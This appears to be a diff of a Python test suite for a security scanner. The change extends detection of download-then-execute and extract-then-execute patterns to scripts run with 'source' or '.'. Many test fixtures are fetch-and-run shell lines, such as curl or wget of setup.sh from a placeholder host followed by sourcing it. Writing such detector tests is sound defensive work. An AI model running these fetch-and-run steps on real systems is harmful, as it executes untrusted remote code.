@@ -782,16 +782,7 @@ class Suite(unittest.TestCase):
             self.assertLess(time.monotonic() - start, 2.0)
             self.assertEqual(findings, [])
 
-    def test_source_dot_after_download_silent(self):
-        # G59 (docs/G59-STUDY.md §2, TP1/TP2/TP5–TP10): execution
-        # through `source`/`.` of a file the same script downloaded
-        # with an explicit output name fires nothing today — the G25
-        # matcher covers a shell running the file and the file executed
-        # directly, not sourcing it. The study records the branch as a
-        # Phase-2 design; these pins must change deliberately if it
-        # ever ships. Sensitivity controls (sh / direct execution)
-        # still fire, so the silence is the missing branch, not a
-        # failure to see the download.
+    def test_source_dot_after_download_detected(self):
         download = b"curl -o setup.sh https://example.invalid/setup.sh\n"
         for raw in (
             download + b"source setup.sh\n",
@@ -804,7 +795,8 @@ class Suite(unittest.TestCase):
             download + b"echo done; source setup.sh\n",
         ):
             findings = bg.inspect_source(raw)["findings"]
-            self.assertEqual(findings, [])
+            self.assertEqual([f["rule_id"] for f in findings],
+                             ["code.split_download_and_execute_candidate"])
         for raw in (
             download + b"sh setup.sh\n",
             download + b"./setup.sh\n",
@@ -813,54 +805,45 @@ class Suite(unittest.TestCase):
             self.assertEqual([f["rule_id"] for f in findings],
                              ["code.split_download_and_execute_candidate"])
 
-    def test_source_dot_after_remote_name_download_silent(self):
-        # G59 (docs/G59-STUDY.md §2, TP3/TP4): the remote-name sibling
-        # — `curl -O` / plain `wget` save under the URL's last segment,
-        # and sourcing that name fires nothing today, for the same
-        # reason as the explicit-output form.
+    def test_source_dot_after_remote_name_download_detected(self):
         for raw in (
             b"curl -O https://example.invalid/setup.sh\nsource setup.sh\n",
             b"wget https://example.invalid/setup.sh\n. setup.sh\n",
         ):
             findings = bg.inspect_source(raw)["findings"]
-            self.assertEqual(findings, [])
+            self.assertEqual([f["rule_id"] for f in findings],
+                             ["code.split_download_and_execute_remote_name_candidate"])
 
-    def test_source_dot_under_extracted_tree_silent(self):
-        # G59 (docs/G59-STUDY.md §2, TP11–TP13): sourcing a script
-        # from a tree the same script extracted fires nothing today —
-        # the G41 matcher covers a shell running it and direct
-        # execution, not `source`/`.`, including the explicit -C root.
+    def test_source_dot_under_extracted_tree_detected(self):
         for raw in (
             b"tar -xzf tool-1.2.tar.gz\nsource tool-1.2/install.sh\n",
             b"tar -xzf tool-1.2.tar.gz\n. tool-1.2/install.sh\n",
             b"tar -xzf tool-1.2.tar.gz -C /opt/tools\nsource /opt/tools/install.sh\n",
         ):
             findings = bg.inspect_source(raw)["findings"]
-            self.assertEqual(findings, [])
+            self.assertEqual([f["rule_id"] for f in findings],
+                             ["code.archive_extract_and_execute_candidate"])
         # Sensitivity control: a shell running the same script fires.
         findings = bg.inspect_source(
             b"tar -xzf tool-1.2.tar.gz\nsh tool-1.2/install.sh\n")["findings"]
         self.assertEqual([f["rule_id"] for f in findings],
                          ["code.archive_extract_and_execute_candidate"])
 
-    def test_source_dot_cross_file_pairs_not_correlated(self):
-        # G59 (docs/G59-STUDY.md §2, X1–X3): a download in one file
-        # and a `source`/`.` execution in another produces no
-        # correlation today, and neither does an extraction in one
-        # file with a sourced script under its root in another —
-        # the G37/G43 correlations share the matchers' execution
-        # shape. Sourcing a config in the execution file is no pair
-        # either.
-        download = [b"curl -o setup.sh https://example.invalid/setup.sh\n",
-                    b"source setup.sh\n"]
-        self.assertEqual(
-            bg.correlate_cross_file_download_execute(download)["correlations"], [])
-        extraction = [b"tar -xzf tool-1.2.tar.gz\n",
-                      b"source tool-1.2/install.sh\n"]
-        self.assertEqual(
-            bg.correlate_cross_file_archive_extract_execute(extraction)["correlations"], [])
-        config = [b"curl -o setup.sh https://example.invalid/setup.sh\n",
-                  b"source ~/.bashrc\n"]
+    def test_source_dot_cross_file_pairs_detected(self):
+        expected = [{"download_file_index": 0, "execution_file_index": 1,
+                     "pairs": 1, "classification": "candidate_requires_review"}]
+        download = b"curl -o setup.sh https://example.invalid/setup.sh\n"
+        for command in (b"source ", b". "):
+            files = [download, command + b"setup.sh\n"]
+            self.assertEqual(
+                bg.correlate_cross_file_download_execute(files)["correlations"], expected)
+            files = [b"tar -xzf tool-1.2.tar.gz\n", command + b"tool-1.2/install.sh\n"]
+            pairs = bg.correlate_cross_file_archive_extract_execute(files)["correlations"]
+            self.assertEqual(pairs, [{
+                "extraction_file_index": 0, "execution_file_index": 1,
+                "pairs": 1, "classification": "candidate_requires_review",
+            }])
+        config = [download, b"source ~/.bashrc\n"]
         self.assertEqual(
             bg.correlate_cross_file_download_execute(config)["correlations"], [])
 
@@ -873,8 +856,7 @@ class Suite(unittest.TestCase):
         # whose bare dot follows `jq` rather than a command position.
         # Quoted names, `sh -c` wrapping and `sudo source` are
         # uncovered too, the same narrownesses the shipped branches
-        # have. A future adoption of the §4 design must keep every
-        # case here clean.
+        # have. Match only at a command position.
         download = b"curl -o setup.sh https://example.invalid/setup.sh\n"
         for raw in (
             download + b"source ~/.bashrc\n",
@@ -887,20 +869,77 @@ class Suite(unittest.TestCase):
             download + b"echo . setup.sh\n",
             download + b'source "./setup.sh"\n',
             download + b"sudo source setup.sh\n",
+            download + b"  source setup.sh\n",
             download + b'sh -c "source setup.sh"\n',
         ):
             findings = bg.inspect_source(raw)["findings"]
             self.assertEqual(findings, [])
 
     def test_source_dot_many_lines_stay_fast(self):
-        # G59: 2,000 `source` lines scan fast with zero findings —
-        # the download matcher is tried and fails on the execution
-        # half, and the scan stays linear.
-        raw = b"source setup.sh\n" * 2000
-        start = time.monotonic()
-        findings = bg.inspect_source(raw)["findings"]
-        self.assertLess(time.monotonic() - start, 2.0)
-        self.assertEqual(findings, [])
+        # Keep the downloaded-name set fixed and exercise the execution
+        # pass on both matching commands and rejected near matches.
+        download = b"curl -o setup.sh https://example.invalid/setup.sh\n"
+        cpu_times = []
+        for count in (2000, 8000):
+            raw = download + b"source setup.sh.old\n" * count + b". ./setup.sh\n"
+            start = time.monotonic()
+            cpu_start = time.process_time()
+            findings = bg.inspect_source(raw)["findings"]
+            cpu_times.append(time.process_time() - cpu_start)
+            self.assertLess(time.monotonic() - start, 2.0)
+            self.assertEqual([f["rule_id"] for f in findings],
+                             ["code.split_download_and_execute_candidate"])
+        # Allow measurement noise while guarding against quadratic growth.
+        self.assertLess(cpu_times[1], 6 * cpu_times[0] + 0.01)
+
+    def test_source_dot_single_file_name_boundaries(self):
+        for setup, target, suffix, rule in (
+            (b"curl -o setup.sh https://example.invalid/setup.sh\n",
+             b"setup.sh", b"setup.sh.old", "split_download_and_execute"),
+            (b"curl -O https://example.invalid/setup.sh\n",
+             b"setup.sh", b"setup.sh.old", "split_download_and_execute_remote_name"),
+            (b"tar -xzf tool.tar.gz\n", b"tool/install.sh",
+             b"tool.old/install.sh", "archive_extract_and_execute"),
+        ):
+            for command in (b"sh ", b"./", b"source ", b". "):
+                with self.subTest(rule=rule, command=command):
+                    self.assertEqual(bg.inspect_source(setup + command + suffix)["findings"], [])
+                    self.assertEqual(bg.inspect_source(
+                        setup + command + target + b"+old")["findings"], [])
+                    findings = bg.inspect_source(setup + command + target + b"; echo ok")["findings"]
+                    self.assertEqual([item["rule_id"] for item in findings],
+                                     [f"code.{rule}_candidate"])
+
+    def test_source_dot_same_file_suppresses_cross_file_pair(self):
+        for setup, command, correlate, rule in (
+            (b"curl -o setup.sh https://example.invalid/setup.sh\n", b"source setup.sh",
+             bg.correlate_cross_file_download_execute, "split_download_and_execute"),
+            (b"tar -xzf tool.tar.gz\n", b". tool/install.sh",
+             bg.correlate_cross_file_archive_extract_execute, "archive_extract_and_execute"),
+        ):
+            findings = bg.inspect_source(setup + command)["findings"]
+            self.assertEqual([item["rule_id"] for item in findings],
+                             [f"code.{rule}_candidate"])
+            self.assertEqual(correlate([setup, setup + command])["correlations"], [])
+
+    def test_source_dot_malformed_rejected(self):
+        setup = b"curl -o setup.sh https://example.invalid/setup.sh\n"
+        archive = b"tar -xzf tool.tar.gz\n"
+        for first, command, correlate in (
+            (setup, b"source setup.sh\n", bg.correlate_cross_file_download_execute),
+            (archive, b". tool/install.sh\n", bg.correlate_cross_file_archive_extract_execute),
+        ):
+            for invalid in (b"\xff", b"\x00"):
+                with self.assertRaisesRegex(bg.BoundaryError, "unsupported_encoding"):
+                    bg.inspect_source(first + command + invalid)
+                with self.assertRaisesRegex(bg.BoundaryError, "unsupported_encoding"):
+                    correlate([first, command + invalid])
+
+    def test_source_dot_size_cap(self):
+        setup = b"curl -o setup.sh https://example.invalid/setup.sh\n"
+        (self.project / "big.sh").write_bytes(
+            setup + b"source setup.sh\n" + b" " * bg.MAX_FILE_BYTES)
+        self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
 
     def test_credential_in_header_or_url_negatives(self):
         # A variable reference, a too-short lookalike, a token with no
@@ -1352,7 +1391,7 @@ class Suite(unittest.TestCase):
         # An extraction alone, an execution alone, an extraction followed
         # by an unrelated execution, by inspection, or by a top-level
         # file; create/list modes (tar -c/-t, unzip -l); execution before
-        # extraction; execution through sh -c or source; an explicit
+        # extraction; execution through sh -c; an explicit
         # -C directory (the stem tree does not apply) or a variable
         # directory (the location is unknown); and a bare ".tar.gz"
         # filename with no tar command at all: none of these is an
@@ -1370,7 +1409,6 @@ class Suite(unittest.TestCase):
             b"tar -xzf tool.tar.gz\n./install.sh\n",
             b"tar -xzf tool.tar.gz -C /tmp/pkg\nsh tool/install.sh\n",
             b"tar -xzf tool.tar.gz -C $TMP\nsh tool/install.sh\n",
-            b"tar -xzf tool.tar.gz\nsource tool/install.sh\n",
             b"tar -xzf tool.tar.gz\nsh tool-1.2.3/install.sh\n",
         ):
             findings = bg.inspect_source(raw)["findings"]
@@ -1507,10 +1545,7 @@ class Suite(unittest.TestCase):
         # direction, a remote-name URL with no usable local name, a
         # comment mention, an execution through "sh -c", or a case
         # mismatch: none of these is a cross-file split
-        # download-and-execute of the same file. (A prefix-related
-        # name — executing "setup.sh.old" after a download of
-        # "setup.sh" — DOES correlate, like the G25 rule; see
-        # test_cross_file_prefix_name_matches_like_g25.)
+        # download-and-execute of the same file.
         for files in (
             [b"curl -o setup.sh https://example.invalid/setup.sh\n"],
             [b"sh setup.sh\n"],
@@ -1537,18 +1572,21 @@ class Suite(unittest.TestCase):
         self.assertEqual(
             bg.correlate_cross_file_download_execute(files)["correlations"], [])
 
-    def test_cross_file_prefix_name_matches_like_g25(self):
-        # The correlation shares the G25/G29 execution shape, including
-        # its recorded narrowness: a downloaded name followed by a word
-        # boundary matches, so executing "setup.sh.old" in another file
-        # correlates with a download of "setup.sh" — the same
-        # false-positive class the G25 rule already has, kept as one
-        # documented narrowness rather than a second behaviour.
-        for second in (b"sh setup.sh.old\n", b"./setup.sh.old\n"):
-            result = bg.correlate_cross_file_download_execute(
-                [b"curl -o setup.sh https://example.invalid/setup.sh\n", second])
-            self.assertEqual(len(result["correlations"]), 1)
-            self.assertEqual(result["correlations"][0]["pairs"], 1)
+    def test_cross_file_execution_name_boundaries(self):
+        for setup, target, suffix, correlate in (
+            (b"curl -o setup.sh https://example.invalid/setup.sh\n", b"setup.sh",
+             b"setup.sh.old", bg.correlate_cross_file_download_execute),
+            (b"curl -O https://example.invalid/setup.sh\n", b"setup.sh",
+             b"setup.sh.old", bg.correlate_cross_file_download_execute),
+            (b"tar -xzf tool.tar.gz\n", b"tool/install.sh",
+             b"tool.old/install.sh", bg.correlate_cross_file_archive_extract_execute),
+        ):
+            for command in (b"sh ", b"./", b"source ", b". "):
+                with self.subTest(setup=setup, command=command):
+                    self.assertEqual(correlate([setup, command + suffix])["correlations"], [])
+                    pairs = correlate([setup, command + target])["correlations"]
+                    self.assertEqual(len(pairs), 1)
+                    self.assertEqual(pairs[0]["pairs"], 1)
 
     def test_cross_file_download_and_execute_in_shell_scripts(self):
         # Synthetic multi-file workspace: one script downloads, the
@@ -5306,7 +5344,7 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "19")
         self.assertEqual(result["entries_evaluated"], 222)
-        # The G52 header-or-URL residual precedes the new G59 residual.
+        # Only the G52 header-or-URL residual remains.
         header_ids = (
             "n87-curl-url-final-segment-id-v1-sk",
             "n88-curl-url-final-segment-id-users-ghp",
@@ -5319,23 +5357,18 @@ class Corpus(unittest.TestCase):
             "n95-curl-url-final-segment-id-flags-sk",
             "n96-curl-url-final-segment-id-trailing-slash-ghp",
         )
-        expected_mismatches = (
-            [(entry_id, [], [header]) for entry_id in header_ids]
-            + [(entry_id, [rule], []) for entry_id, rule in zip(positive_ids[:13], positive_rules)]
-            + [(entry_id, "correlation", "no_correlation") for entry_id in positive_ids[13:]]
-        )
-        self.assertEqual(len(result["mismatches"]), 25)
+        expected_mismatches = [(entry_id, [], [header]) for entry_id in header_ids]
         self.assertEqual([(m["id"], m["expected"], m["actual"]) for m in result["mismatches"]],
                          expected_mismatches)
-        for key, expected in (("true_positives", 85), ("false_positives", 10),
-                              ("false_negatives", 13), ("precision", 85 / 95),
-                              ("recall", 85 / 98)):
+        for key, expected in (("true_positives", 98), ("false_positives", 10),
+                              ("false_negatives", 0), ("precision", 98 / 108),
+                              ("recall", 1.0)):
             self.assertEqual(result["overall"][key], expected, key)
 
         special_rules = {
-            explicit: (7, 0, 8, 1.0, 7 / 15),
-            remote: (11, 0, 2, 1.0, 11 / 13),
-            archive: (5, 0, 3, 1.0, 5 / 8),
+            explicit: (15, 0, 0, 1.0, 1.0),
+            remote: (13, 0, 0, 1.0, 1.0),
+            archive: (8, 0, 0, 1.0, 1.0),
             header: (24, 10, 0, 24 / 34, 1.0),
         }
         self.assertEqual(len(result["per_rule"]), 15)
@@ -5349,11 +5382,10 @@ class Corpus(unittest.TestCase):
                 else:
                     self.assertEqual(metrics["precision"], 1.0)
                     self.assertEqual(metrics["recall"], 1.0)
-        for key, tp, tn, recall in (("correlation", 8, 9, 8 / 9),
-                                    ("archive_correlation", 7, 11, 7 / 8)):
+        for key, tp, tn in (("correlation", 9, 9), ("archive_correlation", 8, 11)):
             self.assertEqual(result[key], {
-                "true_positives": tp, "false_positives": 0, "false_negatives": 1,
-                "true_negatives": tn, "precision": 1.0, "recall": recall,
+                "true_positives": tp, "false_positives": 0, "false_negatives": 0,
+                "true_negatives": tn, "precision": 1.0, "recall": 1.0,
             })
         self.assertEqual([gap["id"] for gap in result["known_gaps"]],
                          ["x01-poisoned-agents-md", "x02-poisoned-issue", "x03-poisoned-setup"])
@@ -6477,14 +6509,16 @@ class BenignRegression(unittest.TestCase):
                 self.assertEqual(block["correlations"], [])
                 self.assertFalse(block["partial"])
 
-        # G59 §4 would correlate a same-name source. Shipped G37 has
-        # no source/dot branch, so even sourcing setup.sh stays silent.
+        # The same-name source is the sensitivity control for G62.
         (self.project / second).write_text("source setup.sh\n", encoding="utf-8")
         report = bg.scan(str(self.workspace), "project", [first, second])
         block = report["cross_file_correlations"]
         self.assertEqual(block["status"], "correlated")
         self.assertEqual(block["files_correlated"], [0, 1])
-        self.assertEqual(block["correlations"], [])
+        self.assertEqual(block["correlations"], [{
+            "download_file_index": 0, "execution_file_index": 1,
+            "pairs": 1, "classification": "candidate_requires_review",
+        }])
 
     def test_benign_startup_download_execution_controls(self):
         name = "b55-startup-source-config.sh"
